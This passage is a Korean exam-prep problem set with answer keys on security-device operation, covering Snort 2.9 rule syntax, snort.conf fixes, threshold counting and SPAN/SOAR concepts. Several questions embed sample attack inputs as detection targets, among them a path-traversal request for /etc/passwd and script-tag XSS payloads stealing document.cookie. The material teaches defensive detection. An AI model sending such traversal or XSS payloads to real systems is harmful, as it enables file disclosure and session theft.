@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>보안장비 운영 — 문제편 — 정보보안기사 실기편</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">실기편 · PART 4 침해사고 분석 및 대응 · K16</p>
+<h1>보안장비 운영 — 문제편</h1>
+<p class="lead">단답형 31문제, 서술형 9문제, 실무형 5문제. 모든 문제에 모범답안·채점 기준·해설을 붙였다. 단답형은 다르게 써도 맞는 답이 있으면 인정 답안을 함께 적었다. 개념은 <a href="../concepts/k16-security-devices.html">K16 개념(실습)편</a>을, 원리는 <a href="../../pilgi/vol2-concepts/s20-network-security-devices-concept.html">필기 SECTION 20</a>을 본다. Snort는 2.9 문법, iptables는 iptables(8)·iptables-extensions(8) 문법을 기준으로 한다. 따로 말하지 않으면 HTTP(HyperText Transfer Protocol) 서버용 변수 HTTP_SERVERS·HTTP_PORTS와 HOME_NET·EXTERNAL_NET 변수가 snort.conf에 정의되어 있고, http_inspect 전처리기(Preprocessor)가 켜져 있다고 가정한다. 바이트 위치는 0부터 센다.</p>
+
+<nav class="toc">
+<strong>순서</strong>
+<ol>
+<li><a href="#p1">단답형 (01~31)</a></li>
+<li><a href="#p2">서술형 (32~40)</a></li>
+<li><a href="#p3">실무형 (41~45)</a></li>
+<li><a href="#p4">단답형 빠른 정답표</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 단답형 -->
+<h2 id="p1">단답형</h2>
+
+<section class="q" id="q01">
+<div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">장비 배치</span><span class="tag">난이도 하</span></div>
+<p class="q-body">어느 기관이 보안장비를 다음과 같이 구성하려 한다. (가)~(다)에 해당하는 용어를 쓰시오.</p>
+<div class="q-box"><p>(가) 코어 스위치의 특정 포트를 지나는 트래픽을 다른 포트로 복사해 그 포트에 연결한 IDS가 받아 보게 하는 스위치 기능</p><p>(나) 방화벽이 허용한 80번 포트 안의 공격은 WAF가, 내부로 들어온 감염 단말은 NAC·EDR이 잡도록, 판단 근거가 다른 장비를 겹겹이 두어 한 겹이 뚫려도 다음 겹이 막게 하는 설계 원칙</p><p>(다) SIEM이 올린 경보를 받아 위협 정보 조회, 방화벽 차단 등록, 처리 티켓 발행을 미리 정한 플레이북대로 자동 처리하는 솔루션</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) SPAN(Switched Port Analyzer) (나) 심층 방어(Defense in Depth) (다) SOAR(Security Orchestration, Automation and Response)</p>
+<p>인정 답안: (가) "포트 미러링(Port Mirroring)", "미러 포트". (나) "다층 방어". TAP(Test Access Point)은 스위치(Switch) 기능이 아니라 회선에 끼우는 별도 장치이므로 (가)에서 0점.</p>
+<p>채점 기준(3점): 칸당 1점. (다)에 SIEM(Security Information and Event Management)이나 ESM(Enterprise Security Management)을 쓰면 0점(경보를 만드는 쪽이지 대응을 자동화하는 쪽이 아니다).</p>
+<p>해설: SPAN은 스위치가 지정한 포트의 트래픽을 다른 포트로 복사하는 기능이다. 보안장비는 "어디에 서서(배치), 무엇을 보고(판단 근거), 무엇을 하는가(대응)"로 구별한다. SPAN으로 복사본을 받는 IDS는 원본 패킷을 버릴 수 없으므로 탐지·경보만 하고, 멈춰도 서비스에 영향이 없다. 방화벽(Firewall)은 IP·포트를, WAF(Web Application Firewall)는 HTTP 내용을, NAC(Network Access Control)는 접속 전 단말 상태를, EDR(Endpoint Detection and Response)은 단말의 행위를 보므로 한 장비가 못 보는 것을 다른 장비가 본다. 겹이 늘면 SIEM이 모아 올리는 경보와 처리 업무가 늘어나므로 SOAR가 반복 대응을 자동화한다. 배치 지도는 <a href="../concepts/k16-security-devices.html#s1">개념편 1절</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q02">
+<div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">snort.conf</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음은 어느 서버의 snort.conf 일부다. 관리자는 local.rules에 웹 공격 룰을 넣었고, 사내 웹 서비스는 10.20.1.15의 TCP 80과 8000에서 운영된다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>1  ipvar HOME_NET 10.20.0.0/16
+2  ipvar EXTERNAL_NET !$HOME_NET
+3  ipvar WEB_SERVERS 10.20.1.15
+4  (  A  ) WEB_PORTS [80,8000]
+5  var RULE_PATH /etc/snort/rules
+6  preprocessor http_inspect: global iis_unicode_map unicode.map 1252
+7  preprocessor http_inspect_server: server default profile all ports { 80 }
+8  output alert_fast: alert.fast
+9  # include $RULE_PATH/local.rules
+10 include threshold.conf</code></pre></div>
+<p class="q-body">(가) 4행의 빈칸 A에 들어갈 선언 키워드를 쓰시오. (나) local.rules의 룰에서 경보가 하나도 나지 않는다. 원인이 되는 행 번호와 고칠 내용을 쓰시오. (다) (나)를 고친 뒤에도 8000번 포트로 오는 요청에는 <code>http_uri</code>를 쓴 룰이 맞지 않는다. 원인이 되는 행 번호와 고칠 내용을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) portvar (나) 9행. include 줄이 주석 처리되어 local.rules를 읽지 않으므로 맨 앞 <code>#</code>을 지운다. (다) 7행. http_inspect가 HTTP로 해석하는 포트 목록에 8000이 없으므로 <code>ports { 80 8000 }</code>으로 고친다.</p>
+<p>인정 답안: (가) 옛 형식 <code>var</code>(2.9에서도 읽히지만 용도별 선언이 권장이므로 0.5점). (다) 포트를 추가한 다른 표기(<code>ports { 8000 80 }</code> 등).</p>
+<p>채점 기준(3점): 칸당 1점. (나)·(다)는 행 번호 0.5점, 고칠 내용 0.5점. (다)에 룰의 포트 칸이나 4행만 고친다고 쓰면 0점(룰의 헤더 칸이 이미 8000을 포함해도 전처리기가 HTTP 버퍼를 만들지 않는다).</p>
+<p>해설: IP 변수는 <code>ipvar</code>, 포트 변수는 <code>portvar</code>, 경로 변수는 <code>var</code>로 선언한다. "룰은 맞는데 경보가 없다"의 흔한 원인은 룰 파일이 include되지 않았거나, 필요한 전처리기·포트 설정이 빠진 경우다. http_uri·http_header 같은 수식어는 http_inspect가 그 포트의 트래픽을 HTTP로 해석해 버퍼를 나눠 줘야 동작한다. 고친 뒤에는 <code>snort -T -c snort.conf</code>로 문법을 검사하고 재시작한다. 설정 파일의 구조는 <a href="../concepts/k16-security-devices.html#s2">개념편 2.2</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q03">
+<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Snort 헤더</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음은 "외부에서 내부 메일 서버의 SMTP 포트로 가는 TCP 패킷을 탐지해 경보를 낸다"는 Snort 룰의 헤더다. (가)~(다)에 들어갈 값을 쓰시오.</p>
+<div class="q-box"><pre><code>(가) tcp $EXTERNAL_NET any (나) $HOME_NET (다)</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) alert, (나) <code>-&gt;</code>, (다) 25</p>
+<p>인정 답안: (다)에 SMTP(Simple Mail Transfer Protocol) 포트 변수를 정의해 두었다면 그 변수(예: <code>$SMTP_PORTS</code>)도 인정. (나)에 <code>&lt;&gt;</code>는 양방향이라 요구와 다르므로 부분 점수.</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 log를 쓰면 0점(기록만 하고 경보를 내지 않는다). (나)에 <code>&lt;-</code>는 문법 오류로 0점.</p>
+<p>해설: 룰 헤더(Rule Header)는 동작·프로토콜·출발지 IP·출발지 포트·방향·목적지 IP·목적지 포트의 일곱 칸이다. 경보는 alert, 외부에서 내부로 가는 방향은 <code>-&gt;</code>, SMTP는 TCP(Transmission Control Protocol) 25번이다. Snort의 방향 연산자는 <code>-&gt;</code>와 <code>&lt;&gt;</code> 두 가지뿐이다.</p>
+</details>
+</section>
+
+<section class="q" id="q04">
+<div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Snort 옵션</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<p class="q-body">Snort 룰에 관한 다음 빈칸을 채우시오.</p>
+<div class="q-box"><p>(가) 바로 앞 content를 대소문자 구분 없이 비교하게 하는 옵션 이름</p><p>(나) 관리자가 직접 만든 룰에 쓰는 sid의 최솟값</p><p>(다) 룰을 고칠 때마다 1씩 올리는 개정 번호 옵션 이름</p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) nocase, (나) 1,000,000, (다) rev</p>
+<p>인정 답안: (나) "1000000", "백만".</p>
+<p>채점 기준(3점): 칸당 1점. (나)에 100이나 1,000을 쓰면 0점.</p>
+<p>해설: sid는 100 미만이 예약, 100~999,999가 Snort 배포 룰, 1,000,000 이상이 사용자 정의(Local) 룰이다. nocase는 바로 앞의 content 하나에만 적용되므로 content가 둘이면 각각 붙인다. 경보에 찍히는 [1:1000001:2]는 [gid:sid:rev]다.</p>
+</details>
+</section>
+
+<section class="q" id="q05">
+<div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">offset·depth</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">다음 룰 옵션이 아래 페이로드에 일치하는지 쓰고, 일치하지 않는다면 offset은 그대로 두고 일치하게 만드는 depth의 최솟값을 쓰시오.</p>
+<div class="q-box"><p>옵션: <code>content:"upload"; offset:5; depth:6;</code></p><p>페이로드: <code>POST /upload.php HTTP/1.1</code></p></div>
+<div class="write-lines"></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 불일치, depth 최솟값 7</p>
+<p>채점 기준(3점): 판정 1.5점, 최솟값 1.5점. 판정 없이 7만 쓰면 1.5점.</p>
+<p>해설: P(0) O(1) S(2) T(3) 공백(4) /(5) u(6) p(7) l(8) o(9) a(10) d(11)이므로 "upload"는 6~11번에 있다. 창은 offset부터 offset + depth − 1까지, 즉 5~10번이다. 문자열 끝(11)이 창 끝(10)을 넘으므로 불일치다. 창 끝이 11 이상이 되려면 5 + depth − 1 ≥ 11, depth ≥ 7이다. depth는 길이이지 끝 위치가 아니라는 점, offset이 0부터 센다는 점을 묻는 문제다.</p>
+</details>
+</section>
+
+<section class="q" id="q06">
+<div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">distance·within</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 옵션이 페이로드 (가)와 (나)에 각각 일치하는지 쓰시오.</p>
+<div class="q-box"><p>옵션: <code>content:"PASS"; content:"1234"; distance:1; within:4;</code></p><p>(가) <code>PASS 1234</code> &nbsp;&nbsp; (나) <code>PASS 01234</code></p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 일치, (나) 불일치</p>
+<p>채점 기준(3점): 각 1.5점.</p>
+<p>해설: PASS는 0~3번에 일치하고 끝 다음 위치는 4다. distance 1로 5번부터, within 4로 5~8번이 창이다. (가)의 1234는 5~8번이라 창에 꼭 맞는다. (나)는 5번이 0이고 1234가 6~9번이어서 9번이 창 밖이다. distance·within은 앞 content가 일치한 위치를 기준으로 하는 상대 위치 옵션으로, "PASS 바로 뒤의 값이 정확히 1234인가"처럼 순서와 거리를 함께 거는 데 쓴다.</p>
+</details>
+</section>
+
+<section class="q" id="q07">
+<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">flow</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">TCP 연결이 성립된 세션에서 웹 서버가 클라이언트에게 보내는 응답만 검사하도록 Snort 룰에 넣을 flow 옵션을 완성된 형태로 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>flow:to_client,established;</code></p>
+<p>인정 답안: <code>flow:from_server,established;</code>, 두 값의 순서를 바꾼 <code>flow:established,to_client;</code>.</p>
+<p>채점 기준(3점): 방향 1.5점, established 1.5점. to_server를 쓰면 방향 0점.</p>
+<p>해설: flow는 stream5 전처리기가 추적한 세션 정보로 방향(to_server/to_client)과 상태(established 등)를 조건으로 건다. 응답 속 오류 메시지·정보 노출을 찾는 룰은 to_client, 요청 속 공격 문자열을 찾는 룰은 to_server다. established를 걸면 핸드셰이크 없이 시그니처(Signature) 문자열만 뿌리는 경보 폭주 유도 패킷에 반응하지 않는다.</p>
+</details>
+</section>
+
+<section class="q" id="q08">
+<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">비페이로드 옵션</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 Snort 룰의 (가)·(나)가 탐지하려는 패킷을 각각 쓰고, (다)의 빈칸을 채우시오.</p>
+<div class="q-box"><p>(가) <code>alert icmp $EXTERNAL_NET any -&gt; $HOME_NET any (msg:"R1"; itype:0; dsize:&gt;1400; sid:1000611; rev:1;)</code></p><p>(나) <code>alert tcp any any -&gt; $HOME_NET any (msg:"R2"; flags:S; sameip; sid:1000612; rev:1;)</code></p><p>(다) 패킷 덤프에서 TCP 플래그 바이트가 <code>0x29</code>인 패킷과 플래그가 정확히 같은 패킷만 잡는 옵션: <code>flags:(&nbsp;&nbsp;&nbsp;&nbsp;);</code></p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 외부에서 내부로 오는, 데이터가 1,400바이트를 넘는 ICMP(Internet Control Message Protocol) 에코 응답(Echo Reply) 패킷 (나) 출발지 IP와 목적지 IP가 같은 SYN(Synchronize) 패킷, 곧 랜드 공격(Land Attack) (다) FPU</p>
+<p>인정 답안: (가) "큰 ping 응답", "1,400바이트 초과 에코 응답". (다) 문자 순서를 바꾼 <code>UPF</code> 등.</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 "Echo Request(요청)"라고 쓰면 0점(itype 0과 8을 바꿈), 크기 조건을 빠뜨리면 0.5점. (나)에 "같은 IP"만 쓰고 공격 이름이 없어도 1점. (다)에 <code>+FPU</code>는 다른 비트가 함께 켜진 패킷도 맞으므로 0.5점.</p>
+<p>해설: (가) ICMP 유형 0은 Echo Reply, 8은 Echo Request다. dsize는 헤더를 뺀 데이터 크기다. 내부가 보낸 적 없는 큰 응답이 외부에서 쏟아지면 반사형 DoS(Denial of Service)의 피해 쪽이거나 ICMP로 자료를 실어 나르는 통로를 의심한다. (나) sameip는 출발지와 목적지 주소가 같은 패킷을 잡는다. 정상 통신에서는 생기지 않는다. (다) 플래그 바이트는 높은 비트부터 CWR 0x80, ECE 0x40, URG(Urgent) 0x20, ACK(Acknowledgment) 0x10, PSH(Push) 0x08, RST(Reset) 0x04, SYN 0x02, FIN(Finish) 0x01이다. 0x29 = 0x20 + 0x08 + 0x01이므로 URG·PSH·FIN만 켜진 패킷이고, 이것이 XMAS 스캔(Xmas Scan)의 조합이다. 수식어 없는 flags는 지정한 비트만 정확히 켜져 있어야 맞는다.</p>
+</details>
+</section>
+
+<section class="q" id="q09">
+<div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">threshold</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">"출발지 IP별로 세어 60초 동안 10번 이상 룰이 맞으면 그 구간에 경보를 한 번만 낸다"를 Snort 2.9 룰의 threshold 옵션으로 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>threshold:type both, track by_src, count 10, seconds 60;</code></p>
+<p>인정 답안: type·track·count·seconds 네 인자의 순서를 바꿔 쓴 것(쉼표로 구분하면 순서는 상관없다).</p>
+<p>채점 기준(3점): type both 1.2점, track by_src 0.6점, count 10 0.6점, seconds 60 0.6점. type threshold(10번째마다)나 limit(앞 10개)를 쓰면 type 점수 0.</p>
+<p>해설: limit는 처음 N개만, threshold는 N번째마다, both는 N번째에 한 번만 경보한다. "N번 이상이면 한 번"은 both다. 무차별 대입(Brute Force)처럼 횟수 자체가 공격의 증거일 때 쓴다. Snort 2.9는 룰 안 threshold 대신 detection_filter와 설정 파일의 event_filter를 권장하지만, 시험은 threshold 세 유형을 자주 묻는다.</p>
+</details>
+</section>
+
+<section class="q" id="q10">
+<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">빈도 계산</span><span class="tag">난이도 상</span></div>
+<p class="q-body">같은 출발지에서 30초 동안 같은 룰이 18번 맞았다. 룰의 빈도 옵션이 (가)일 때와 (나)일 때 각각 경보가 몇 건 나가는지 쓰시오.</p>
+<div class="q-box"><p>(가) <code>threshold:type threshold, track by_src, count 4, seconds 60;</code></p><p>(나) <code>detection_filter:track by_src, count 4, seconds 60;</code></p></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 4건, (나) 14건</p>
+<p>채점 기준(3점): 각 1.5점. (가)에 1건(both로 착각), (나)에 15건(4번째부터로 착각)은 0점.</p>
+<p>해설: 18번 모두 60초 구간 안이다. (가) type threshold는 4번째마다 경보하므로 4·8·12·16번째, 4건이다. (나) detection_filter는 count를 넘은 뒤, 즉 5번째부터 맞는 것으로 처리하므로 5~18번째, 14건이다. 같은 수 4라도 "N번째마다", "N 초과부터"로 뜻이 다르다는 점이 핵심이다.</p>
+</details>
+</section>
+
+<section class="q" id="q11">
+<div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Snort 운영</span><span class="tag">난이도 하</span></div>
+<p class="q-body">local.rules에 새 룰을 추가한 뒤 Snort를 재시작하기 전에, 설정 파일과 룰의 문법만 검사하고 종료하도록 실행하는 명령을 쓰시오. 설정 파일은 /etc/snort/snort.conf다.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> <code>snort -T -c /etc/snort/snort.conf</code></p>
+<p>인정 답안: 옵션 순서가 다른 <code>snort -c /etc/snort/snort.conf -T</code>, 인터페이스 옵션 <code>-i</code>를 더한 형태.</p>
+<p>채점 기준(3점): <code>-T</code> 1.8점, <code>-c 설정 파일</code> 1.2점.</p>
+<p>해설: <code>-T</code>(test)는 설정과 include된 룰 파일을 모두 읽어 오류가 없으면 성공 메시지를 내고 끝난다. depth가 찾는 문자열보다 짧은 룰, 세미콜론이 빠진 룰처럼 Snort가 시작하지 못하게 하는 오류를 운영 중단 없이 미리 잡는다.</p>
+</details>
+</section>
+
+<section class="q" id="q12">
+<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">HTTP 버퍼</span><span class="tag">난이도 중</span></div>
+<p class="q-body">공격자가 <code>GET /view.php?f=%2e%2e%2f%2e%2e%2fetc%2fpasswd</code>를 보냈다. % 인코딩된 문자열 <code>%2e%2e</code> 자체를 찾으려면 content 뒤에 붙일 HTTP 버퍼 수식어는 무엇인지 쓰고, 인코딩이 풀린 <code>../</code>를 찾으려면 무엇을 붙이는지 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> 인코딩 원문: http_raw_uri, 디코딩된 값: http_uri</p>
+<p>채점 기준(3점): 각 1.5점.</p>
+<p>해설: http_inspect 전처리기는 URI를 % 디코딩·경로 정리한 정규화 버퍼(http_uri)와 보낸 그대로의 버퍼(http_raw_uri)로 나눈다. 인코딩 우회를 잡으려면 정규화 버퍼를 보고, "정상 클라이언트는 이 부분을 인코딩할 이유가 없다"처럼 인코딩 자체를 이상 징후로 볼 때는 원문 버퍼를 본다. 이 요청의 <code>../</code>는 <code>?</code> 뒤 매개변수 값에 있으므로 디코딩된 http_uri 버퍼에 그대로 남는다. 반면 경로 부분에 넣은 <code>../</code>(예: <code>/a/../../etc/passwd</code>)는 http_inspect의 디렉터리 정규화로 정리되어 http_uri에 남지 않으므로, 그런 요청은 http_raw_uri나 버퍼 수식어 없는 content로 찾는다. 경로 조작(Path Traversal)은 <a href="../concepts/k11-web-app-vuln.html">K11</a>에서 다룬다.</p>
+</details>
+</section>
+
+<section class="q" id="q13">
+<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">pcre</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 룰에 관해 물음에 답하시오.</p>
+<div class="q-box"><pre><code>alert tcp $EXTERNAL_NET any -&gt; $HTTP_SERVERS $HTTP_PORTS (msg:"WEB-ATTACK manage page probe"; flow:to_server,established; content:"/manage/"; nocase; http_uri; pcre:"/\/manage\/[a-z]+\.jsp/Ui"; sid:1000731; rev:1;)</code></pre></div>
+<p class="q-body">(가) pcre 끝의 수식어 <code>U</code>가 뜻하는 검사 범위를 쓰시오. (나) 요청 <code>GET /Manage/Login.JSP HTTP/1.1</code>이 이 룰에 맞는지 쓰고 근거를 한 줄로 쓰시오. (다) 이 룰이 pcre만 쓰지 않고 content를 함께 둔 이유를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) http_inspect가 정규화한 URI 버퍼(http_uri와 같은 범위)에서 찾는다. (나) 일치. content는 nocase라 <code>/Manage/</code>에 맞고, pcre의 <code>i</code> 수식어로 대소문자를 무시하므로 <code>[a-z]+</code>가 Login에, <code>\.jsp</code>가 .JSP에 맞는다. (다) 정규식 비교는 비싸므로, 고정 문자열 content로 후보 패킷을 먼저 거르고 pcre는 걸러진 패킷에서만 확인용으로 돌리기 위해서다.</p>
+<p>인정 답안: (다) "빠른 패턴(Fast Pattern)으로 다중 패턴 매칭에 넣기 위해", "성능(탐지 엔진 부하) 때문".</p>
+<p>채점 기준(3점): 칸당 1점. (나)는 판정 0.5점, 근거 0.5점. (나)에 "불일치(대문자라서)"는 0점. (다)에 "정확도를 높이려고"만 쓰면 0.5점.</p>
+<p>해설: pcre(Perl Compatible Regular Expressions)는 <code>pcre:"/정규식/수식어";</code> 형식이다. 정규식 안의 <code>/</code>와 <code>.</code>은 특수 문자이므로 역슬래시로 이스케이프했다. <code>i</code>는 대소문자 무시, <code>U</code>·<code>H</code>·<code>P</code>는 각각 정규화 URI·HTTP 헤더·요청 본문 버퍼, <code>R</code>은 앞 content 일치 끝부터 찾는 상대 위치이며 U·H·P·R은 Snort 전용 수식어다. Snort는 룰마다 content 하나를 빠른 패턴으로 골라 모든 룰의 빠른 패턴을 한 번에 찾으므로, pcre만 있는 룰은 모든 패킷에서 정규식을 돌려 느리다. 수식어 표는 <a href="../concepts/k16-security-devices.html#s4">개념편 4.5</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q14">
+<div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">FTP 룰</span><span class="tag">난이도 중</span></div>
+<p class="q-body">"외부에서 내부 FTP 서버(TCP 21)로 공용 계정 guest로 로그인하려는 명령을 대소문자 구분 없이 탐지한다. USER 명령은 페이로드 맨 앞에 있어야 하고, 계정 이름은 USER 뒤 공백 한 칸 다음에 온다"는 요구로 쓴 룰이다. (가)~(다)에 들어갈 가장 좁은 값을 쓰시오.</p>
+<div class="q-box"><pre><code>alert tcp $EXTERNAL_NET any -&gt; $HOME_NET 21 (msg:"FTP guest login attempt"; flow:to_server,established; content:"USER"; nocase; depth:(가); content:"guest"; nocase; distance:(나); within:(다); sid:1000741; rev:1;)</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 4 (나) 1 (다) 5</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 5 이상을 쓰면 맨 앞이 아닌 USER까지 맞으므로 0.5점. (다)에 6 이상을 쓰면 공백이 두 칸 이상인 명령까지 맞아 "공백 한 칸"이라는 요구보다 넓으므로 0.5점. (가)·(다)에 4·5보다 작은 값은 찾는 문자열보다 짧아 룰 오류이므로 0점.</p>
+<p>해설: USER는 0~3번이므로 <code>depth:4</code>로 창을 0~3번에 묶으면 페이로드가 USER로 시작할 때만 맞는다. USER 끝 다음 위치는 4번이고, 공백 1바이트를 건너뛰는 <code>distance:1</code>로 5번부터 보며, <code>within:5</code>로 창을 5~9번, 곧 guest(5바이트)가 꼭 들어갈 길이로 묶는다. 검산하면 <code>user GUEST</code>는 nocase라 맞고, <code>USER  guest</code>(공백 두 칸)는 guest가 6~10번에 있어 창 끝 9번을 넘으므로 맞지 않는다. within은 찾는 문자열이 창 안에 들어오는지만 보므로, 계정 이름 뒤에 글자가 더 붙은 경우까지 가르려면 조건을 따로 더해야 한다. 같은 구조의 익명 로그인 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.1</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q15">
+<div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">XSS 룰</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 룰과 요청을 보고 물음에 답하시오.</p>
+<div class="q-box"><pre><code>alert tcp $EXTERNAL_NET any -&gt; $HTTP_SERVERS $HTTP_PORTS (msg:"WEB-ATTACK script tag in URI"; flow:to_server,established; content:"&lt;script"; nocase; http_uri; sid:1000742; rev:1;)
+
+요청 ①  GET /news/list.jsp?keyword=%3cSCRIPT%3ealert(document.cookie)%3c/script%3e HTTP/1.1
+요청 ②  POST /board/write.jsp HTTP/1.1  (본문: title=hi&amp;content=&lt;script&gt;alert(1)&lt;/script&gt;)</code></pre></div>
+<p class="q-body">(가) 요청 ①이 이 룰에 맞는지 쓰시오. (나) 요청 ②가 이 룰에 맞는지 쓰시오. (다) 요청 ②와 같은 공격도 탐지하려고 content는 그대로 두고 룰을 하나 더 만들 때, <code>http_uri</code> 대신 붙일 HTTP 버퍼 수식어를 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) 일치 (나) 불일치 (다) http_client_body</p>
+<p>채점 기준(3점): 칸당 1점. (다)에 http_header는 0점.</p>
+<p>해설: (가) http_uri 버퍼는 http_inspect가 % 인코딩을 푼 값이므로 <code>%3cSCRIPT</code>는 <code>&lt;SCRIPT</code>로 비교되고, nocase가 있어 대문자도 맞는다. 인코딩으로 문자열을 숨기는 우회는 정규화 버퍼에서 풀린다. (나) 스크립트가 URI가 아니라 요청 본문에 있으므로 URI 버퍼만 보는 이 룰에는 맞지 않는다. 게시판 글쓰기처럼 POST 본문에 넣는 저장형 XSS(Stored XSS)를 잡으려면 (다)처럼 본문 버퍼를 보는 룰을 따로 둔다. 크로스 사이트 스크립팅(XSS, Cross-Site Scripting)의 원리와 조치는 <a href="../concepts/k11-web-app-vuln.html">K11</a>에, 룰은 <a href="../concepts/k16-security-devices.html#s7">개념편 7.2</a>에 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q16">
+<div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">응답 룰</span><span class="tag">난이도 중</span></div>
+<p class="q-body">내부 문서 서버 172.16.5.20은 TCP 8080으로 웹 서비스를 한다. "이 서버가 외부 클라이언트에게 보내는 응답에 /etc/passwd 첫 줄 형태(<code>root:x:0:0:</code>)가 들어 있으면 탐지한다"는 룰을 완성하고 물음에 답하시오.</p>
+<div class="q-box"><pre><code>alert tcp (가) -&gt; $EXTERNAL_NET any (msg:"INFO-LEAK passwd in response"; flow:(나); content:"root:x:0:0:"; sid:1000743; rev:1;)</code></pre></div>
+<p class="q-body">(다) 이 룰과, URI 속 경로 조작 요청을 탐지하는 룰이 같은 클라이언트 포트의 세션에서 잇달아 경보를 냈다. 어떻게 판단해야 하는지 쓰시오.</p>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> (가) <code>172.16.5.20 8080</code> (나) <code>to_client,established</code> (다) 요청 룰은 공격 시도, 응답 룰은 그 결과다. 같은 세션에서 짝지어 났으므로 실제로 파일이 유출된(공격이 성공한) 것으로 판단하고 대응 우선순위를 올린다.</p>
+<p>인정 답안: (나) <code>from_server,established</code>, 두 값의 순서를 바꾼 형태.</p>
+<p>채점 기준(3점): 칸당 1점. (가)에 <code>any 8080</code>이나 <code>172.16.5.20 any</code>는 0.5점(검사 대상이 넓어진다). (나)에 to_server는 0점. (다)에 "공격 시도"만 쓰면 0점.</p>
